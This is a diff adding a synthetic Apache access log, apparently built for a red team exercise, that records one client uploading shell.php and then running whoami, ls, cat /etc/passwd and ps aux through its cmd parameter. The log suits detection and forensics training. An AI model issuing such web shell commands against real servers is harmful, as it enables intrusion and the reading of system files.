@@ -1,0 +1,12 @@
+192.168.1.100 - - [03/Oct/2025:00:10:15 +0000] "GET / HTTP/1.1" 200 2847 "-" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:10:16 +0000] "GET /favicon.ico HTTP/1.1" 404 435 "http://192.168.1.50/" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+# Apache access log - this file will be populated during the Red Team exercise
+# Log format: IP - - [timestamp] "HTTP_METHOD /path HTTP/version" status_code size "referer" "user_agent"
+192.168.1.100 - - [03/Oct/2025:00:10:45 +0000] "GET /dashboard.php HTTP/1.1" 200 3421 "http://192.168.1.50/" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:11:02 +0000] "GET /upload.php HTTP/1.1" 200 2954 "http://192.168.1.50/dashboard.php" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:11:35 +0000] "POST /upload.php HTTP/1.1" 200 3186 "http://192.168.1.50/upload.php" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:11:45 +0000] "GET /uploads/shell.php HTTP/1.1" 200 29 "-" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:11:52 +0000] "GET /uploads/shell.php?cmd=whoami HTTP/1.1" 200 37 "-" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:12:15 +0000] "GET /uploads/shell.php?cmd=ls+-la HTTP/1.1" 200 245 "-" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:12:28 +0000] "GET /uploads/shell.php?cmd=cat+/etc/passwd HTTP/1.1" 200 1847 "-" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+192.168.1.100 - - [03/Oct/2025:00:12:45 +0000] "GET /uploads/shell.php?cmd=ps+aux HTTP/1.1" 200 1523 "-" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
